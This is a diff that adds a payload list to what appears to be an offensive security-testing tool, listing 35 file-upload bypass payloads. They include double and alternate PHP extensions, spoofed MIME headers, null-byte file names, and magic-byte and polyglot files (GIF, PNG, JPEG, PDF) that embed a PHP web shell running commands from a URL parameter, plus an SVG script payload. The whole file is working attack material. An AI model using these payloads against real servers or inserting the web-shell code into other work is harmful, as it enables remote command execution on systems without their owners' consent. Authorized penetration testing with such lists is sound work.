@@ -1,0 +1,57 @@
+# ======================================================
+# Upload Bypass - File Upload Security Testing
+# Description: Extension bypass, MIME spoofing, magic byte injection, polyglot, size bypass, null byte, double extension
+# Count: 35 payloads
+# Usage: qaher -target URL -payload payloads/upload_bypass.txt -type upload
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: payload|bypass_type|vector|severity
+
+# ========== Extension Bypass (8) ==========
+shell.php.jpg|extension|double_ext|high
+shell.php.jpg|extension|double |high
+shell.php5|extension|php5|high
+shell.phtml|extension|phtml|high
+shell.php7|extension|php7|high
+shell.php8|extension|php8|high
+shell.phar|extension|phar|high
+shell.pht|extension|pht|high
+
+# ========== MIME Spoofing (5) ==========
+Content-Type: image/jpeg|mime|jpeg|high
+Content-Type: image/png|mime|png|high
+Content-Type: image/gif|mime|gif|high
+Content-Type: application/pdf|mime|pdf|high
+Content-Type: text/plain|mime|text|medium
+
+# ========== Magic Byte Injection (5) ==========
+\x47\x49\x46\x38\x39\x61<?php system($_GET['cmd']); ?>|magic_bytes|gif89a|critical
+\x89\x50\x4E\x47\x0D\x0A\x1A\x0A<?php system($_GET['cmd']); ?>|magic_bytes|png|critical
+\xFF\xD8\xFF\xE0<?php system($_GET['cmd']); ?>|magic_bytes|jpeg|critical
+\x25\x50\x44\x46<?php system($_GET['cmd']); ?>|magic_bytes|pdf|critical
+\x42\x4D<?php system($_GET['cmd']); ?>|magic_bytes|bmp|critical
+
+# ========== Polyglot (4) ==========
+GIF89a<?php system($_GET['cmd']); ?>//r00t//polyglot|polyglot|gif_php|critical
+\x89PNG\r\n\x1a\n<?php echo shell_exec($_GET['cmd']); ?>|polyglot|png_php|critical
+%PDF-1.4\n1 0 obj\n<< /Type /Catalog /Pages 2 0 R >>\nendobj\n2 0 obj\n<< /Type /Pages /Kids [3 0 R] /Count 1 >>\nendobj\n3 0 obj\n<< /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] >>\nendobj\nxref\n0 4\n0000000000 65535 f \n0000000009 00000 n \n0000000058 00000 n \n0000000115 00000 n \n0000000171 00000 n\ntrailer\n<< /Size 4 /Root 1 0 R >>\nstartxref\n190\n%%EOF\n<?php system($_GET['cmd']); ?>|polyglot|pdf_php|critical
+<svg xmlns="http://www.w3.org/2000/svg"><script>alert(1)</script></svg>|polyglot|svg_xss|high
+
+# ========== Null Byte / Truncation (4) ==========
+shell.php%00.jpg|null_byte|null_php|critical
+shell.php%00.png|null_byte|null_png|critical
+shell.asp%00.jpg|null_byte|null_asp|critical
+shell.aspx%00.jpg|null_byte|null_aspx|critical
+
+# ========== Size Bypass (3) ==========
+Content-Length: 999999999|size|oversized|medium
+Content-Range: bytes 0-1000000/2000000|size|range_upload|medium
+Content-Encoding: chunked|size|chunked|medium
+
+# ========== Additional (6) ==========
+shell.php. |extension|trailing_dot|high
+shell.php. .jpg|extension|dot_dot|high
+shell.php::$DATA|extension|ntfs_stream|high
+shell.php..jpg|extension|double_dot|high
+shell.php.bak|extension|bak|medium
+shell.php.txt|extension|txt_disguise|high
